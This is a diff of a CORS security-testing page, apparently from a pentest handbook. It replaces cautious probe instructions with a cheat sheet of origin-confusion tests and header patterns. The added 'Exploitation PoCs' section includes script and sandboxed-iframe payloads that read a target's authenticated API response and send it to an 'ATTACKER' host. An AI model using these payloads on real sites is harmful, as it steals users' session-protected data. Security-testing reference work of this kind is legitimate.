@@ -37,114 +37,96 @@ Cross-Origin Resource Sharing controls which external origins may read responses
 
 <details open>
 
-<summary>Origin Validation</summary>
+<summary>Origin Reflection Tests</summary>
 
-{% code title="Probe a foreign origin" overflow="wrap" %}
-```bash
-curl -sS -D - -o /dev/null 'https://api.example/account' -H 'Origin: https://other.example'
-```
-{% endcode %}
-
-Compare Access-Control-Allow-Origin against the supplied value and check whether credentials are allowed.
-
-{% code title="Compare related hostnames" overflow="wrap" %}
+{% code title="Reflected origin test" overflow="wrap" %}
 ```text
-https://api.example.other.example
-https://other-api.example
-https://api.example:444
-http://api.example
+Origin: https://evil.com → check if Access-Control-Allow-Origin echoes it
 ```
 {% endcode %}
 
-These are distinct origins. Test exact host, scheme, and port checks rather than assuming substring matching.
-
-{% code title="Probe a null origin" overflow="wrap" %}
-```bash
-curl -i 'https://api.example/account' -H 'Origin: null'
+{% code title="Null origin test" overflow="wrap" %}
+```text
+Origin: null → check if null origin is allowed
 ```
 {% endcode %}
 
-A null allowance can apply to sandboxed documents and other opaque origins; establish it in a browser.
+{% code title="Subdomain suffix confusion" overflow="wrap" %}
+```text
+Origin: https://trusted.com.evil.com → subdomain suffix match
+```
+{% endcode %}
+
+{% code title="Domain prefix confusion" overflow="wrap" %}
+```text
+Origin: https://eviltrusted.com → prefix match
+```
+{% endcode %}
+
+{% code title="Credentials + reflected origin = critical" overflow="wrap" %}
+```text
+Check if Access-Control-Allow-Credentials: true with reflected origin
+```
+{% endcode %}
 
 </details>
 
 <details open>
 
-<summary>Browser Proof</summary>
+<summary>Exploitation PoCs</summary>
 
-{% code title="Read a response from another origin" overflow="wrap" %}
-```html
-<pre id="result"></pre>
-<script>
-fetch("https://api.example/account", {credentials: "include"})
-  .then(r => r.text())
-  .then(t => document.getElementById("result").textContent = t)
-  .catch(e => console.log(e));
-</script>
+{% code title="Steal data via reflected origin" overflow="wrap" %}
+```text
+<script>fetch("https://TARGET/api/sensitive",{credentials:"include"}).then(r=>r.text()).then(d=>fetch("https://ATTACKER/log?d="+btoa(d)))</script>
 ```
 {% endcode %}
 
-Host the page on the origin under test. Successful authenticated response access is stronger evidence than curl headers.
-
-{% code title="Create an opaque-origin document" overflow="wrap" %}
-```html
-<iframe sandbox="allow-scripts" srcdoc="<script>fetch('https://api.example/account', {credentials:'include'}).then(r=>r.text()).then(console.log).catch(console.log)</script>"></iframe>
+{% code title="Null origin exploit via sandboxed iframe" overflow="wrap" %}
+```text
+<iframe sandbox="allow-scripts" srcdoc="<script>fetch('https://TARGET/api/sensitive',{credentials:'include'}).then(r=>r.text()).then(d=>fetch('https://ATTACKER/log?d='+btoa(d)))</script>"></iframe>
 ```
 {% endcode %}
 
-The sandbox omits allow-same-origin, producing an opaque origin. Cookie and browser privacy policies can still prevent authenticated access.
+{% code title="Subdomain takeover → CORS exploit chain" overflow="wrap" %}
+```text
+Host PoC on subdomain of trusted domain if wildcard CORS configured
+```
+{% endcode %}
 
-{% code title="Recognize a blocked credential combination" overflow="wrap" %}
-```http
+</details>
+
+<details open>
+
+<summary>Detection Headers</summary>
+
+{% code title="Wildcard — no credential theft possible" overflow="wrap" %}
+```text
 Access-Control-Allow-Origin: *
-Access-Control-Allow-Credentials: true
 ```
 {% endcode %}
 
-Browsers reject wildcard origin for credentialed reads; this pair does not automatically expose session data.
-
-</details>
-
-<details open>
-
-<summary>Preflight and Caching</summary>
-
-{% code title="Inspect requested method and headers" overflow="wrap" %}
-```bash
-curl -i -X OPTIONS 'https://api.example/preferences' -H 'Origin: https://other.example' -H 'Access-Control-Request-Method: PATCH' -H 'Access-Control-Request-Headers: content-type,x-client-id'
+{% code title="Invalid but some servers misconfigure" overflow="wrap" %}
+```text
+Access-Control-Allow-Origin: * + Allow-Credentials: true
 ```
 {% endcode %}
 
-Check allowed origin, methods, and headers, then confirm the browser sends the actual request.
-
-{% code title="Observe a JSON preflight" overflow="wrap" %}
-```javascript
-fetch("https://api.example/preferences", {
-  method: "PATCH", credentials: "include",
-  headers: {"Content-Type": "application/json", "X-Client-Id": "cors-marker"},
-  body: JSON.stringify({theme: "light"})
-});
+{% code title="CRITICAL — full credential theft" overflow="wrap" %}
+```text
+Access-Control-Allow-Origin: <reflected> + Allow-Credentials: true
 ```
 {% endcode %}
 
-Use the Network panel to distinguish OPTIONS from PATCH.
-
-{% code title="Compare origin-dependent responses" overflow="wrap" %}
-```bash
-curl -sS -D - -o /dev/null 'https://api.example/public' -H 'Origin: https://one.example'
-curl -sS -D - -o /dev/null 'https://api.example/public' -H 'Origin: https://two.example'
+{% code title="Null origin with credentials — exploitable" overflow="wrap" %}
+```text
+Access-Control-Allow-Origin: null + Allow-Credentials: true
 ```
 {% endcode %}
 
-When the origin header changes the response, inspect Vary: Origin and any intermediate cache.
-
-{% code title="Inspect readable custom headers" overflow="wrap" %}
-```http
-Access-Control-Expose-Headers: X-Report-Id
-Access-Control-Allow-Origin: https://other.example
+{% code title="Safe — no CORS misconfiguration" overflow="wrap" %}
+```text
+No ACAO header → not vulnerable to CORS attacks
 ```
 {% endcode %}
-
-Response-body access and custom response-header access have different controls. CORS does not authenticate API clients.
 
 </details>
